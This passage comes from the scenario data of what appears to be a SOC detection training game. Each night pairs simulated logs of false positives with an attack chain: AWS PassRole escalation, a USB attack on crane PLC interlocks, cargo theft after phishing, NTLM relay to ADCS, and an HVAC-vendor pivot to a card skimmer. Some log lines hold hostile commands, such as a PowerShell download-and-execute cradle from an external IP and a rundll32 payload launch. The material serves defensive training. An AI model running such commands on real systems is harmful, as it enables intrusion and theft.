+  'key:AKIAHBLAMBDA':['Access key for IAM user "ops-sync" · created tonight by a Lambda function',0],
+  'host:fn-cache-warm':['Lambda function "cache-warm" · created tonight · runs as role ops-admin',0],
+  'user:w.ito':['Wes Ito · Data intern',40],
+  'user:a.kemp':['Ari Kemp · Data intern',40],
+  'host:DEV-LT-44':['Laptop · data intern · w.ito · 10.40.1.44',50],
+  'ip:89.110.79.8':['External · VPS · no history',0]
+ },
+ alias:{'10.40.1.44':'host:DEV-LT-44'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3140: CI deploys Lambda billing-sync v12 at 00:30.`],
+  [1,'ITSM',R`CHG-3142: add organization-wide CloudTrail trail "org-audit" (additional trail).`],
+  [1.5,'Policy',R`Data interns: Athena + Lambda (sandbox). PassRole allowed for "ops-admin" (misconfigured, SEC-441).`],
+  [4,'Proxy',R`host=DEV-LT-44 user=w.ito GET https://free-sql-formatter.app/download/setup.exe`]
+ ],
+ noise:[
+  {id:'n30a',t:66,sev:'Medium',src:'Cloud',title:'Lambda function deployed',
+   desc:'A function was updated in production.',
+   ev:[[66,'CloudTrail',R`UpdateFunctionCode function=billing-sync version=12 by=role/ci-deploy ref=CHG-3140`,1]],
+   hint:'Who deployed it?',explain:'False positive. CI, as scheduled.'},
+  {id:'n30b',t:112,sev:'High',src:'Cloud',title:'CloudTrail configuration changed',
+   desc:'A trail was created or modified.',
+   ev:[[112,'CloudTrail',R`CreateTrail name=org-audit multi-region=true by=role/security-admin ref=CHG-3142`,1]],
+   hint:'Created or stopped?',explain:'False positive. More logging, not less.'},
+  {id:'n30c',t:30,sev:'Low',src:'Cloud',title:'Intern running queries at night',
+   desc:'Athena queries from an intern account after hours.',
+   ev:[[30,'CloudTrail',R`StartQueryExecution user=a.kemp workgroup=interns queries=14 src=corp VPN`,1]],
+   hint:'Allowed workgroup?',explain:'False positive. Normal intern work in the sandbox.'},
+  {id:'n30d',t:196,sev:'Medium',src:'Cloud',title:'IAM policy attached to a role',
+   desc:'A managed policy was attached.',
+   ev:[[196,'CloudTrail',R`AttachRolePolicy role=analytics-ro policy=AthenaReadOnly by=role/terraform-ci ref=CHG-3144`,1]],
+   hint:'Read-only, by Terraform?',explain:'False positive. Least-privilege Terraform change.'}
+ ],
+ chains:[
+  {name:'Main intrusion: intern key → PassRole → admin', main:true, delay:{ent:'ip:89.110.79.8',mins:30},
+   steps:[
+    {id:'n30c1',t:15,stage:'Initial access (stolen key)',sev:'Medium',src:'Cloud',title:'Intern’s access key used from a VPS',
+     desc:'w.ito’s key made calls from hosting infrastructure, not the VPN.',
+     req:[],adds:['key:AKIAHBITO','ip:89.110.79.8'],
+     ev:[[0,'CloudTrail',R`GetCallerIdentity + ListRoles key=AKIAHBITO user=w.ito src=89.110.79.8 ua=Pacu`,1]],
+     hint:'Look at the user agent.',explain:'Real attack. Pacu is a cloud exploitation framework. Revoke AKIAHBITO and block the IP.'},
+    {id:'n30c2',t:50,stage:'Privilege escalation (PassRole)',sev:'High',src:'Cloud',title:'Lambda function created with an admin role',
+     desc:'The intern key created a function that runs as ops-admin.',
+     req:['key:AKIAHBITO'],adds:['host:fn-cache-warm'],
+     ev:[[0,'CloudTrail',R`CreateFunction function=fn-cache-warm role=ops-admin (PassRole) key=AKIAHBITO src=89.110.79.8`,1]],
+     hint:'Read SEC-441.',explain:'Real attack. Now the attacker can run code as an admin. Isolate (delete) fn-cache-warm.'},
+    {id:'n30c3',t:96,stage:'Execution',sev:'High',src:'Cloud',title:'Function URL invoked from the internet',
+     desc:'The new function has a public URL and was invoked.',
+     req:['host:fn-cache-warm'],adds:[],
+     ev:[[0,'CloudTrail',R`CreateFunctionUrlConfig function=fn-cache-warm auth=NONE; Invoke src=89.110.79.8`,1]],
+     hint:'Revoking the intern key doesn’t stop this.',explain:'Real attack. The function is now the attacker’s admin shell.'},
+    {id:'n30c4',t:140,stage:'Persistence',sev:'Critical',src:'Cloud',title:'Function minted a new admin access key',
+     desc:'ops-admin created a user and key from inside the function.',
+     req:['host:fn-cache-warm'],adds:['key:AKIAHBLAMBDA'],
+     ev:[[0,'CloudTrail',R`CreateUser ops-sync + CreateAccessKey key=AKIAHBLAMBDA by=role/ops-admin (session fn-cache-warm)`,1]],
+     hint:'Another key.',explain:'Real attack. Revoke AKIAHBLAMBDA.'},
+    {id:'n30c5',t:190,stage:'Defense evasion',sev:'Critical',src:'Cloud',title:'Main CloudTrail trail stopped',
+     desc:'Logging was turned off on the primary trail.',
+     req:[['host:fn-cache-warm','key:AKIAHBLAMBDA']],adds:[],
+     ev:[[0,'CloudTrail',R`StopLogging trail=main-trail by=ops-sync key=AKIAHBLAMBDA`,1]],
+     hint:'Compare it with the org-audit trail.',explain:'Real attack. Blinding before the big move.'},
+    {id:'n30c6',t:240,stage:'Exfiltration',sev:'Critical',src:'Cloud',title:'Production database snapshot shared externally',fatal:true,
+     desc:'A snapshot was shared to an unknown account.',
+     req:[['host:fn-cache-warm','key:AKIAHBLAMBDA']],adds:[],
+     ev:[[0,'CloudTrail',R`ModifyDBSnapshotAttribute snapshot=prod-billing add=account 5520… key=AKIAHBLAMBDA`,1]],
+     hint:'',explain:'Intern to admin in one PassRole.',
+     lose:'An intern’s key and a sloppy PassRole policy built an admin backdoor out of a serverless function. The billing database is gone.'}
+   ]}
+ ]
+},
+/* =============================== MONTH 2 · WEEK 7 · STEEL & STEAM =============================== */
+/* --------------------------------- NIGHT 31 --------------------------------- */
+{
+ id:'n31', num:31, week:7, name:'Interlock',
+ tag:'The crane network is air-gapped. The USB stick in the engineer\u2019s pocket is not.',
+ based:'USB-borne attacks on air-gapped OT engineering workstations that alter PLC logic and safety interlocks, in the lineage of Stuxnet and TRITON.',
+ brief:'Week 7 is where cyber turns physical. The ship-to-shore cranes at the Wilmington terminal are programmed from an engineering workstation on an isolated network. Tonight a contractor is on site with a laptop and a USB stick.',
+ intel:[
+  'OT network policy: USB media must be scanned at the kiosk (KIOSK-SCAN-1) before use.',
+  'Tonight: planned logic download to Crane 2 (CHG-3201) by v.kemp, 01:00–01:30. Crane 4 has no planned work.',
+  'High wind tonight: expect anemometer alarm floods on all cranes.'
+ ],
+ ents:{
+  'host:ENG-WS-03':['OT engineering workstation · crane PLC programming · 10.60.3.3',200],
+  'host:KIOSK-SCAN-1':['USB scanning kiosk · OT entrance',20],
+  'device:PLC-CRANE-4':['Crane 4 PLC · ship-to-shore crane controller',250],
+  'device:PLC-CRANE-2':['Crane 2 PLC · ship-to-shore crane controller',250],
+  'user:v.kemp':['Vic Kemp · Crane controls engineer',40],
+  'user:o.marsh':['Owen Marsh · Crane OEM contractor',30]
+ },
+ alias:{'10.60.3.3':'host:ENG-WS-03'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3201: v.kemp downloads logic v4.12 to PLC-CRANE-2 tonight 01:00–01:30 (wind interlock tuning).`],
+  [1,'Facilities',R`OEM contractor o.marsh on site 23:00–03:00 for Crane 4 inspection (visual only, no programming).`],
+  [1.5,'Weather',R`Gale warning: gusts to 45 knots after midnight. Cranes stowed.`],
+  [5,'Kiosk',R`KIOSK-SCAN-1 no scans recorded since 22:10.`]
+ ],
+ noise:[
+  {id:'n31a',t:30,sev:'Medium',src:'OT',title:'USB device on the engineering workstation',
+   desc:'A removable drive was mounted on ENG-WS-03.',
+   ev:[[29,'Kiosk',R`KIOSK-SCAN-1 scan device="SanDisk 32GB" owner=v.kemp result=clean files=3 (logic v4.12)`],[30,'OT EDR',R`host=ENG-WS-03 usb_mount device="SanDisk 32GB" user=v.kemp kiosk_scanned=yes`,1]],
+   hint:'Was it scanned?',explain:'False positive. Scanned at the kiosk, owned by the engineer, carrying tonight\u2019s logic files.'},
+  {id:'n31b',t:122,sev:'High',src:'OT',title:'PLC logic download',
+   desc:'New logic was downloaded to a crane PLC.',
+   ev:[[122,'OT',R`plc download device=PLC-CRANE-2 project=STS2_v4.12 user=v.kemp src=ENG-WS-03 ref=CHG-3201`,1]],
+   hint:'Which crane, which ticket?',explain:'False positive. Planned work on Crane 2. Compare it with Crane 4.'},
+  {id:'n31c',t:76,sev:'Medium',src:'OT',title:'Alarm flood on crane HMIs',
+   desc:'Hundreds of alarms in five minutes.',
+   ev:[[76,'HMI',R`alarm flood source=anemometers count=380 cranes=all reason=wind gusts 41kn`,1]],
+   hint:'Read the weather note.',explain:'False positive. The gale.'},
+  {id:'n31d',t:200,sev:'Low',src:'OT',title:'Engineering workstation login',
+   desc:'Interactive logon on the OT engineering workstation.',
+   ev:[[200,'OT',R`login host=ENG-WS-03 user=v.kemp badge=on-site verified`,1]],
+   hint:'On site?',explain:'False positive. The engineer, at the console.'}
+ ],
+ chains:[
+  {name:'Main intrusion: USB → engineering workstation → crane interlock', main:true,
+   steps:[
+    {id:'n31c1',t:14,stage:'Initial access (USB)',sev:'Medium',src:'OT EDR',title:'Unscanned USB drive ran a shortcut on the engineering workstation',
+     desc:'A drive that never went through the kiosk launched a hidden payload.',
+     req:[],adds:['host:ENG-WS-03'],
+     ev:[[0,'OT EDR',R`host=ENG-WS-03 usb_mount device="Generic 16GB" kiosk_scanned=no user=o.marsh`,1],[0.3,'OT EDR',R`host=ENG-WS-03 parent=explorer.exe image=rundll32.exe cmd="rundll32 E:\~WTR4141.tmp,Start" user=o.marsh`,1]],
+     hint:'Compare it with v.kemp\u2019s USB. Was this one scanned?',explain:'Real attack. An unscanned drive on an air-gapped workstation. Isolate ENG-WS-03 and pull the contractor\u2019s access.'},
+    {id:'n31c2',t:52,stage:'Tampering (project files)',sev:'High',src:'OT EDR',title:'PLC project files modified on the engineering workstation',
+     desc:'Crane 4\u2019s logic project changed with no engineer at the console.',
+     req:['host:ENG-WS-03'],adds:[],
+     ev:[[0,'OT EDR',R`host=ENG-WS-03 file_write project=STS4_v4.09 block=FB_Interlock process=rundll32.exe`,1]],
+     hint:'Who edits PLC logic with rundll32?',explain:'Real attack. The safety interlock block was altered.'},
+    {id:'n31c3',t:100,stage:'Download to PLC',sev:'Critical',src:'OT',title:'Logic download to Crane 4 outside maintenance',
+     desc:'Modified logic was pushed to a crane with no planned work.',
+     req:['host:ENG-WS-03'],adds:['device:PLC-CRANE-4'],
+     ev:[[0,'OT',R`plc download device=PLC-CRANE-4 project=STS4_v4.09(mod) user=o.marsh src=ENG-WS-03 ref=none`,1]],
+     hint:'Compare it with CHG-3201.',explain:'Real attack. Lock PLC-CRANE-4 to local control (key switch to RUN/PROG on site).'},
+    {id:'n31c4',t:150,stage:'Safety bypass armed',sev:'Critical',src:'OT',title:'Interlock bypass bit set on Crane 4',
+     desc:'The overload/wind interlock is now bypassed in logic.',
+     req:['device:PLC-CRANE-4'],adds:[],
+     ev:[[0,'OT',R`plc tag device=PLC-CRANE-4 tag=Interlock_Bypass value=TRUE writer=logic (not HMI)`,1]],
+     hint:'Last chance.',explain:'Real attack. The next lift is unsafe.'},
+    {id:'n31c5',t:206,stage:'Physical impact',sev:'Critical',src:'OT',title:'Crane 4 moved in high wind with the interlock bypassed',fatal:true,
+     desc:'An uncommanded trolley movement during gusts.',
+     req:['device:PLC-CRANE-4'],adds:[],
+     ev:[[0,'OT',R`device=PLC-CRANE-4 event=trolley motion wind=44kn interlock=bypassed`,1]],
+     hint:'',explain:'Cyber became physical.',
+     lose:'Crane 4 moved in a 44-knot gust with its interlock bypassed. Nobody was hurt this time, but the terminal is closed, regulators are on site, and the logic came in on a USB stick.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 32 --------------------------------- */
+{
+ id:'n32', num:32, week:7, name:'Cargo',
+ tag:'Nobody stole data tonight. They stole a trailer full of laptops.',
+ based:'Cyber-enabled strategic cargo theft, which surged in 2024–2026: compromised dispatcher and load-board accounts are used to redirect high-value freight to fake carriers.',
+ brief:'Harborline brokers loads to thousands of small carriers through its TMS (transportation management system). Tonight\u2019s target is a $1.2M load of electronics leaving Charlotte at 04:00.',
+ intel:[
+  'Strategic cargo theft is up sharply: fraudsters pose as carriers or hijack dispatcher accounts to redirect loads.',
+  'Load L-88213 (electronics, $1.2M) picks up in Charlotte at 04:00.',
+  'Tonight: dispatch lead u.ortega updates two carrier contacts (REQ-9401), and a new carrier is onboarded with verified insurance (CHG-3210).'
+ ],
+ ents:{
+  'user:h.walsh':['Hana Walsh · Night dispatcher',40],
+  'user:u.ortega':['Ulla Ortega · Dispatch lead',40],
+  'domain:swiftline-freight-llc.com':['Domain registered 4 days ago',0],
+  'domain:tms-harborline-login.com':['Domain registered 3 days ago',0],
+  'ip:62.233.50.12':['External · VPS · no history',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`REQ-9401: u.ortega updates contacts for 2 long-time carriers (verified by phone).`],
+  [1,'ITSM',R`CHG-3210: onboard carrier Delmar Transport (MC verified, insurance cert on file, 11 years active).`],
+  [1.5,'TMS',R`Load L-88213: electronics, value $1.2M, pickup Charlotte 04:00, carrier Ridgeway Freight.`],
+  [9,'Email',R`inbound to=h.walsh subject="TMS password expiring tonight" link=https://tms-harborline-login.com/reset`]
+ ],
+ noise:[
+  {id:'n32a',t:44,sev:'Medium',src:'TMS',title:'Carrier contact details changed',
+   desc:'Phone and email changed for two carriers.',
+   ev:[[44,'TMS',R`carrier update count=2 by=u.ortega verification=callback ref=REQ-9401`,1]],
+   hint:'Callback verified, ticket?',explain:'False positive. Verified updates by the dispatch lead.'},
+  {id:'n32b',t:90,sev:'Medium',src:'TMS',title:'New carrier onboarded at night',
+   desc:'A carrier was added to the approved list.',
+   ev:[[90,'TMS',R`carrier add name="Delmar Transport" mc_age=11y insurance=verified by=u.ortega ref=CHG-3210`,1]],
+   hint:'How old is the carrier?',explain:'False positive. An 11-year-old carrier with verified insurance.'},
+  {id:'n32c',t:140,sev:'Low',src:'Telematics',title:'Truck GPS ping gap',
+   desc:'A truck stopped reporting for 18 minutes.',
+   ev:[[140,'Telematics',R`unit=TRK-4471 gap=18m location=I-40 tunnel segment resumed=yes`,1]],
+   hint:'Did it come back?',explain:'False positive. A tunnel.'},
+  {id:'n32d',t:224,sev:'Medium',src:'TMS',title:'Load-board API usage spike',
+   desc:'Load postings tripled.',
+   ev:[[224,'TMS',R`api postings=3x baseline client=loadboard-sync cause="Monday freight surge" src=published range`,1]],
+   hint:'Known client?',explain:'False positive. Monday volume.'}
+ ],
+ chains:[
+  {name:'Main incident: dispatcher phished → fake carrier → stolen load', main:true, delay:{ent:'domain:tms-harborline-login.com',mins:30},
+   steps:[
+    {id:'n32c1',t:16,stage:'Initial access (phishing)',sev:'Medium',src:'Identity',title:'Dispatcher session from a VPS after visiting a lookalike TMS login',
+     desc:'h.walsh clicked a "password expiring" link, then her account signed in from hosting.',
+     req:[],adds:['user:h.walsh','ip:62.233.50.12','domain:tms-harborline-login.com'],
+     ev:[[-0.5,'Proxy',R`user=h.walsh GET https://tms-harborline-login.com/reset category=Newly registered`,1],[0,'TMS',R`login user=h.walsh src=62.233.50.12 mfa=satisfied (proxied)`,1]],
+     hint:'Look at the domain.',explain:'Real attack. Disable h.walsh, block the domain and the IP.'},
+    {id:'n32c2',t:60,stage:'Reconnaissance',sev:'Medium',src:'TMS',title:'Dispatcher account browsed high-value loads',
+     desc:'Searches filtered by value over $500k.',
+     req:['user:h.walsh'],adds:[],
+     ev:[[0,'TMS',R`search user=h.walsh filter="value>500000 AND pickup<06:00" results=4 src=62.233.50.12`,1]],
+     hint:'Do dispatchers search by value?',explain:'Real attack. Shopping.'},
+    {id:'n32c3',t:108,stage:'Fake carrier',sev:'High',src:'TMS',title:'New carrier added with a 4-day-old domain',
+     desc:'A carrier was onboarded by the night dispatcher, without insurance verification.',
+     req:['user:h.walsh'],adds:['domain:swiftline-freight-llc.com'],
+     ev:[[0,'TMS',R`carrier add name="Swiftline Freight LLC" mc_age=2w email=@swiftline-freight-llc.com insurance=pending by=h.walsh`,1]],
+     hint:'Compare it with Delmar Transport.',explain:'Real attack. A fake carrier. Block the domain.'},
+    {id:'n32c4',t:158,stage:'Load redirect',sev:'Critical',src:'TMS',title:'$1.2M electronics load reassigned to the new carrier',
+     desc:'L-88213 was moved from Ridgeway Freight to Swiftline.',
+     req:['user:h.walsh'],adds:[],
+     ev:[[0,'TMS',R`load L-88213 carrier Ridgeway→Swiftline Freight LLC by=h.walsh src=62.233.50.12 notify_original_carrier=suppressed`,1]],
+     hint:'Last chance before pickup.',explain:'Real attack. Call the shipper and reverse it.'},
+    {id:'n32c5',t:300,stage:'Theft',sev:'Critical',src:'Telematics',title:'Load picked up by the fake carrier and gone dark',fatal:true,
+     desc:'The trailer left Charlotte and its tracker went silent.',
+     req:['user:h.walsh'],adds:[],
+     ev:[[0,'TMS',R`load L-88213 status=picked up carrier=Swiftline tracking=offline`,1]],
+     hint:'',explain:'Cargo theft by login.',
+     lose:'At 04:00 a "carrier" with a two-week-old MC number drove off with $1.2M of laptops. The trailer\u2019s tracker went dark at the first rest stop.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 33 --------------------------------- */
+{
+ id:'n33', num:33, week:7, name:'Tailgate',
+ tag:'A badge used at two doors 300 meters apart, 40 seconds apart. Then a new device in conference room 2B.',
+ based:'Physical intrusions with cloned access badges and rogue network implants ("drop boxes"), followed by NTLM relay to AD Certificate Services web enrollment (ESC8).',
+ brief:'Your SOC also watches physical security for the Wilmington HQ. Tonight there\u2019s a cleaning crew, a contractor fixing door 4, and a board meeting room nobody locked.',
+ intel:[
+  'Badge clones of older 125 kHz cards take seconds with cheap readers.',
+  'HQ network jacks use NAC, but conference rooms have an exception for AV gear (NET-77).',
+  'ADCS web enrollment on CA-01 still accepts NTLM (ESC8, remediation in January).'
+ ],
+ ents:{
+  'user:badge-4471':['Access badge #4471 · assigned to c.fischer (HR) · 125 kHz legacy card',30],
+  'user:c.fischer':['Cara Fischer · HR coordinator',40],
+  'host:ROGUE-PI':['Unknown device · MAC b8:27:eb:… · conference room 2B jack · 10.20.30.77',0],
+  'host:CA-01':['Enterprise certificate authority · web enrollment enabled · 10.20.0.30',400],
+  'user:svc_scanner':['Service account · MFP scan-to-folder (NTLM)',60],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'ip:5.188.86.172':['External · VPS · no history',0]
+ },
+ alias:{'10.20.30.77':'host:ROGUE-PI','10.20.0.30':'host:CA-01','10.20.0.10':'host:DC-01'},
+ bg:[
+  [0.5,'Facilities',R`cleaning crew on floors 1–3 until 01:00. Contractor repairing door 4 (FAC-212).`],
+  [1,'Audit',R`NET-77: NAC exception for conference room AV ports (2A, 2B, 3C).`],
+  [1.5,'Audit',R`ESC8: CA-01 web enrollment accepts NTLM. Fix scheduled January.`],
+  [3,'HR',R`c.fischer on PTO until Dec 15 (out of state).`]
+ ],
+ noise:[
+  {id:'n33a',t:26,sev:'Medium',src:'Facilities',title:'Door held open alarm',
+   desc:'Door 4 held open for 9 minutes.',
+   ev:[[26,'Badge',R`door=DOOR-4 status=held_open 9m note="contractor repair FAC-212"`,1]],
+   hint:'Facilities ticket?',explain:'False positive. The repair job.'},
+  {id:'n33b',t:66,sev:'Low',src:'Facilities',title:'Badge denied',
+   desc:'An expired badge was rejected.',
+   ev:[[66,'Badge',R`door=LOBBY badge=badge-3310 result=denied reason=expired (contractor end date Dec 1)`,1]],
+   hint:'Denied is good.',explain:'False positive. An expired contractor badge did what it should.'},
+  {id:'n33c',t:110,sev:'Medium',src:'Network',title:'New device on the guest Wi-Fi',
+   desc:'An unknown phone joined the guest network.',
+   ev:[[110,'NAC',R`guest wifi new device vendor=Apple host=iPhone-cleaning-lead isolation=client-isolated vlan=guest`,1]],
+   hint:'Which network?',explain:'False positive. A phone on the isolated guest Wi-Fi.'},
+  {id:'n33d',t:204,sev:'Low',src:'Network',title:'Printer re-joined the network',
+   desc:'A printer port flapped and re-authenticated.',
+   ev:[[204,'NAC',R`port flap host=MFP-2F auth=802.1X cert result=allowed`,1]],
+   hint:'Authenticated?',explain:'False positive. A printer re-authenticating with its certificate.'}
+ ],
+ chains:[
+  {name:'Main intrusion: cloned badge → drop box → NTLM relay', main:true, delay:{ent:'ip:5.188.86.172',mins:25},
+   steps:[
+    {id:'n33c1',t:12,stage:'Physical access (cloned badge)',sev:'Medium',src:'Facilities',title:'Same badge at two doors 300 m apart within 40 seconds',
+     desc:'Impossible travel, physical edition. The badge owner is on PTO out of state.',
+     req:[],adds:['user:badge-4471'],
+     ev:[[0,'Badge',R`badge=badge-4471 door=PARKING-GATE time=23:12:05; door=HQ-SIDE time=23:12:45 distance=300m holder=c.fischer`,1]],
+     hint:'Read the HR note.',explain:'Real attack. A cloned badge. Disable badge-4471 and send security to the floor.'},
+    {id:'n33c2',t:40,stage:'Implant (drop box)',sev:'High',src:'Network',title:'Unknown device on a conference room jack',
+     desc:'A Raspberry Pi-like device got an IP on the corporate VLAN through a NAC exception.',
+     req:['user:badge-4471'],adds:['host:ROGUE-PI','ip:5.188.86.172'],
+     ev:[[0,'NAC',R`port=2B-04 mac=b8:27:eb:3a:11:9c host=ROGUE-PI ip=10.20.30.77 vlan=corp (NET-77 exception)`,1],[1,'Firewall',R`src=ROGUE-PI dst=5.188.86.172:443 proto=tls (reverse tunnel)`,1]],
+     hint:'Who uses conference rooms at midnight?',explain:'Real attack. A drop box with a reverse tunnel. Isolate ROGUE-PI and block the IP.'},
+    {id:'n33c3',t:90,stage:'Discovery',sev:'Medium',src:'Network',title:'Rogue device scanning the corporate network',
+     desc:'Port scans and LLMNR poisoning from 10.20.30.77.',
+     req:['host:ROGUE-PI'],adds:[],
+     ev:[[0,'IDS',R`src=ROGUE-PI scan=SMB,HTTP targets=/16 + LLMNR/NBT-NS responder activity`,1]],
+     hint:'Responder means credentials are next.',explain:'Real attack. Capturing NTLM authentications.'},
+    {id:'n33c4',t:140,stage:'NTLM relay',sev:'Critical',src:'PKI',title:'Certificate issued to the DC via relayed NTLM',
+     desc:'A coerced DC authentication was relayed to CA-01 web enrollment.',
+     req:['host:ROGUE-PI'],adds:['user:svc_scanner'],
+     ev:[[0,'Win 4887',R`host=CA-01 requester=DC-01$ via=HTTP web enrollment src=10.20.30.77 (relayed NTLM) template=DomainController`,1],[0.5,'Win 4624',R`host=CA-01 account=svc_scanner src=10.20.30.77 auth=NTLM (captured hash used)`,1]],
+     hint:'Read ESC8.',explain:'Real attack. The attacker now holds a certificate for the domain controller. Isolate the device now.'},
+    {id:'n33c5',t:196,stage:'Domain compromise',sev:'Critical',src:'Identity',title:'DCSync with the forged DC certificate',fatal:true,
+     desc:'PKINIT as DC-01$ from the rogue device, then replication.',
+     req:['host:ROGUE-PI'],adds:[],
+     ev:[[0,'Win 4662',R`host=DC-01 subject=DC-01$ (PKINIT cert) right=DS-Replication-Get-Changes-All src=10.20.30.77`,1]],
+     hint:'',explain:'From a parking lot to domain admin.',
+     lose:'A cloned badge, a $35 computer behind a conference room TV and an old ADCS setting. The domain is gone, and the attacker drove off before security reached the second floor.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 34 --------------------------------- */
+{
+ id:'n34', num:34, week:7, name:'Thermostat',
+ tag:'The HVAC vendor can reach the building controller. The building controller can reach everything.',
+ based:'Third-party HVAC and building-management vendor access used to pivot into corporate IT, the classic path behind the 2013 Target breach, and still common wherever networks are flat.',
+ brief:'Harborline HQ\u2019s heating and cooling are managed by CoolAir Services through a remote portal into the building management server. That server was never moved off the corporate VLAN.',
+ intel:[
+  'BMS-SRV-01 sits on the corporate VLAN (NET-90, segmentation project unfunded).',
+  'CoolAir uses one shared account, coolair_svc, for all technicians.',
+  'Tonight: CoolAir pushes a scheduled firmware update to the rooftop units (CHG-3230), and facilities changes setpoints for the weekend.'
+ ],
+ ents:{
+  'vendor:CoolAir':['CoolAir Services remote portal · HVAC/BMS vendor access',120],
+  'user:coolair_svc':['Shared CoolAir technician account',60],
+  'host:BMS-SRV-01':['Building management server · HVAC · corporate VLAN · 10.20.70.5',150],
+  'host:PORTAL-WEB':['Customer portal web server · payments · 10.20.80.10',400],
+  'user:svc_backup':['Service account · backups · local admin on servers',150],
+  'user:f.ruiz':['Fran Ruiz · Facilities manager',40],
+  'ip:109.205.213.30':['External · VPS · no history',0]
+ },
+ alias:{'10.20.70.5':'host:BMS-SRV-01','10.20.80.10':'host:PORTAL-WEB'},
+ bg:[
+  [0.5,'Audit',R`NET-90: BMS-SRV-01 on corporate VLAN. Segmentation project unfunded.`],
+  [1,'ITSM',R`CHG-3230: CoolAir firmware push to rooftop units RTU-1..6, 23:30–00:30, via portal (named tech, MFA).`],
+  [1.5,'Facilities',R`f.ruiz sets weekend setpoints tonight.`]
+ ],
+ noise:[
+  {id:'n34a',t:28,sev:'Medium',src:'Vendor',title:'Vendor remote session to the building server',
+   desc:'CoolAir connected to BMS-SRV-01.',
+   ev:[[28,'CoolAir',R`portal session tech=ana.duarte(named) mfa=yes target=BMS-SRV-01 action=firmware push RTU-1..6 ref=CHG-3230`,1]],
+   hint:'Named tech, MFA, ticket?',explain:'False positive. The scheduled firmware job by a named technician with MFA.'},
+  {id:'n34b',t:72,sev:'Low',src:'BMS',title:'Temperature setpoints changed',
+   desc:'Building setpoints changed on all floors.',
+   ev:[[72,'BMS',R`setpoint change floors=1-6 heat=62F by=f.ruiz note="weekend schedule"`,1]],
+   hint:'Facilities?',explain:'False positive. The weekend schedule.'},
+  {id:'n34c',t:128,sev:'Medium',src:'BMS',title:'HVAC alarm: rooftop unit offline',
+   desc:'RTU-4 stopped responding.',
+   ev:[[128,'BMS',R`alarm RTU-4 offline 6m reason=firmware reboot (CHG-3230) recovered=yes`,1]],
+   hint:'Recovered?',explain:'False positive. A firmware reboot.'},
+  {id:'n34d',t:206,sev:'Medium',src:'Identity',title:'Backup account logon to many servers',
+   desc:'svc_backup authenticated to 30 servers.',
+   ev:[[206,'Win 4624',R`account=svc_backup hosts=30 src=BKP-01 process=VeeamAgent schedule=nightly`,1]],
+   hint:'From where?',explain:'False positive. Nightly backups from the backup server.'}
+ ],
+ chains:[
+  {name:'Main intrusion: HVAC vendor → BMS → payment servers', main:true, delay:{ent:'ip:109.205.213.30',mins:30},
+   steps:[
+    {id:'n34c1',t:14,stage:'Initial access (vendor)',sev:'Low',src:'Vendor',title:'Shared vendor account session from an unknown IP',
+     desc:'coolair_svc opened a portal session from a VPS, with no ticket and no named tech.',
+     req:[],adds:['vendor:CoolAir','user:coolair_svc','ip:109.205.213.30'],
+     ev:[[0,'CoolAir',R`portal session user=coolair_svc (shared) mfa=no src=109.205.213.30 target=BMS-SRV-01 ticket=none`,1]],
+     hint:'Compare it with the named-tech session.',explain:'Real attack. Suspend CoolAir, disable coolair_svc and block the IP.'},
+    {id:'n34c2',t:50,stage:'Foothold on BMS server',sev:'Medium',src:'EDR',title:'Interactive shell on the building management server',
+     desc:'The vendor session spawned cmd and PowerShell on BMS-SRV-01.',
+     req:['user:coolair_svc'],adds:['host:BMS-SRV-01'],
+     ev:[[0,'Sysmon 1',R`host=BMS-SRV-01 parent=CoolAirAgent.exe image=powershell.exe cmd="Invoke-WebRequest http://109.205.213.30/t.ps1 | iex"`,1]],
+     hint:'HVAC software doesn\u2019t need PowerShell download cradles.',explain:'Real attack. Isolate BMS-SRV-01.'},
+    {id:'n34c3',t:96,stage:'Discovery (flat network)',sev:'High',src:'IDS',title:'Building server scanning the corporate network',
+     desc:'BMS-SRV-01 is scanning IT subnets.',
+     req:['host:BMS-SRV-01'],adds:[],
+     ev:[[0,'IDS',R`src=BMS-SRV-01 scan targets=10.20.0.0/16 ports=445,3389,1433 (NET-90 flat VLAN)`,1]],
+     hint:'Read NET-90.',explain:'Real attack. Nothing stops it reaching IT.'},
+    {id:'n34c4',t:146,stage:'Credential access',sev:'High',src:'Identity',title:'Backup account used from the building server',
+     desc:'svc_backup (cached on BMS-SRV-01 from an old backup agent) authenticated to the payment web server.',
+     req:['host:BMS-SRV-01'],adds:['user:svc_backup','host:PORTAL-WEB'],
+     ev:[[0,'Win 4624',R`host=PORTAL-WEB type=3 account=svc_backup src=10.20.70.5`,1]],
+     hint:'Compare it with tonight\u2019s nightly backups.',explain:'Real attack. Same account, wrong source. Disable svc_backup and isolate PORTAL-WEB.'},
+    {id:'n34c5',t:196,stage:'Payment page compromise',sev:'Critical',src:'EDR',title:'Payment page modified on the portal server',fatal:true,
+     desc:'checkout.js was altered to copy card data.',
+     req:[['user:svc_backup','host:BMS-SRV-01']],adds:[],
+     ev:[[0,'FIM',R`host=PORTAL-WEB file=/var/www/checkout/checkout.js changed by=svc_backup hash=new`,1]],
+     hint:'',explain:'Thermostat to card skimmer.',
+     lose:'A shared HVAC vendor login, a building server on the corporate VLAN and a cached backup password: the payment page is skimming cards, just like 2013.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 35 --------------------------------- */
+{
+ id:'n35', num:35, week:7, name:'Port Down',
+ tag:'Ransomware just hit the OT historian. You have minutes to keep it from the terminal operating system.',
+ based:'2023–2025 ransomware incidents at ports and container terminals that halted operations for days.',
+ brief:'This is an incident-response night. Something is already moving through the IT/OT boundary at the terminal. It\u2019s fast, so prioritize containment over perfect investigation.',
+ intel:[
+  'If the terminal operating system (TOS-APP-01) goes down, the port stops.',
+  'The OT historian service account svc_historian can write to TOS-APP-01 shares.',
+  'Tonight: the IT jump host IT-JUMP-02 gets patched (CHG-3240) and the historian\u2019s weekly export runs at 00:30.'
+ ],
+ ents:{
+  'host:IT-JUMP-02':['IT/OT jump host · 10.60.0.6',200],
+  'host:OT-HIST-02':['OT historian · crane and gate telemetry · 10.60.2.6',300],
+  'host:TOS-APP-01':['Terminal operating system · crane and gate scheduling · 10.30.1.10',500],
+  'user:svc_historian':['Service account · historian exports · writes to TOS shares',150],
